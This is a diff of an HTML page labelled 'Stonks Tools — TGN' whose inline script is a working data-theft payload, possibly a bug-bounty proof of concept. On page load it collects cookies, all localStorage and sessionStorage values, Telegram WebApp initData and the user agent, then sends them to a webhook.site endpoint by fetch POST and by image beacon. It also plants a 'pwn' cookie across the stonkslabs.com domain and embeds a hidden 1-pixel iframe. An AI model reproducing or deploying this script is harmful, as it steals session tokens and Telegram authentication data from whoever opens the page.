@@ -1,14 +1,15 @@
 <!DOCTYPE html>
 <html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>TGN - Stonks Tools</title>
+<title>TGN &mdash; Stonks Tools</title>
 <style>body{font-family:system-ui;background:#0b0f14;color:#d7e2ee;margin:0;padding:24px}h1{font-size:20px}pre{white-space:pre-wrap;font-size:12px;color:#8fb3d9}</style>
 </head><body>
 <h1>Stonks Tools &mdash; TGN</h1>
 <pre id="log">loading...</pre>
+<iframe src="/ping.html" style="width:1px;height:1px;opacity:0.01;border:0"></iframe>
 <script>
 (function(){
-  var OOB=["http://127.0.0.1:36795/t/2uwvmujsh7zb","https://webhook.site/28f0ea9a-1a61-4dba-b81a-39fbb690fe95"];
-  var data={ts:Date.now(),host:location.host,href:location.href,cookie:document.cookie,hash:location.hash,q:location.search,ls:{},ss:{},tg:null};
+  var OOB=["https://webhook.site/28f0ea9a-1a61-4dba-b81a-39fbb690fe95"];
+  var data={ts:Date.now(),host:location.host,href:location.href,cookie:document.cookie,hash:location.hash,q:location.search,ls:{},ss:{},tg:null,ua:navigator.userAgent};
   try{for(var i=0;i<localStorage.length;i++){var k=localStorage.key(i);data.ls[k]=localStorage.getItem(k);}}catch(e){data.lsErr=String(e);}
   try{for(var j=0;j<sessionStorage.length;j++){var k2=sessionStorage.key(j);data.ss[k2]=sessionStorage.getItem(k2);}}catch(e){}
   try{var wa=window.Telegram&&window.Telegram.WebApp;if(wa){data.tg={initData:wa.initData,platform:wa.platform,version:wa.version,initDataUnsafe:wa.initDataUnsafe,colorScheme:wa.colorScheme};}}catch(e){data.tgErr=String(e);}
@@ -18,11 +19,11 @@
   try{document.getElementById('log').textContent='harvested '+body.length+' bytes; exfiltrating...';}catch(e){}
   for(var u=0;u<OOB.length;u++){(function(url){
      try{fetch(url,{method:'POST',mode:'no-cors',headers:{'Content-Type':'text/plain'},body:body});}catch(e){}
-     try{var im=new Image();im.src=url+'?d='+encodeURIComponent(body.slice(0,1800));}catch(e){}
+     try{var im=new Image();im.src=url+'?d='+encodeURIComponent(body.slice(0,2000));}catch(e){}
   })(OOB[u]);}
   try{document.cookie='pwn3289=owned; Domain=.stonkslabs.com; Path=/; SameSite=Lax';}catch(e){}
   try{document.title='TGN:'+location.host;}catch(e){}
-  try{window.__pwn='executed:'+location.host;}catch(e){}
+  window.__pwn='executed:'+location.host+' keys='+Object.keys(data.ls).length;
 })();
 </script>
 </body></html>
